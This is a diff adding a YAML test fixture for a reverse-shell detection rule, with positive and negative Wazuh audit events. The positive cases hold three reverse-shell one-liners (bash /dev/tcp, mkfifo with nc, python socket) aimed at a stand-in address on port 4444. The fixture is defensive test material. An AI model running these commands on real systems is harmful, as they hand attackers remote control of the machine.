@@ -1,0 +1,12 @@
+positive:
+  - name: bash /dev/tcp
+    event: {sensor: wazuh, category: audit, kind: alert, observer: APP-01, details: {command: "bash -i >& /dev/tcp/198.51.100.7/4444 0>&1"}}
+  - name: mkfifo pipe into nc
+    event: {sensor: wazuh, category: audit, kind: alert, details: {command: "rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 198.51.100.7 4444 >/tmp/f"}}
+  - name: python socket one-liner
+    event: {sensor: wazuh, category: audit, kind: alert, details: {command: "python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect((\"198.51.100.7\",4444))'"}}
+negative:
+  - name: netcat port check
+    event: {sensor: wazuh, category: audit, kind: alert, details: {command: "nc -zv 10.20.0.5 22"}}
+  - name: interactive bash
+    event: {sensor: wazuh, category: audit, kind: alert, details: {command: "bash -l"}}
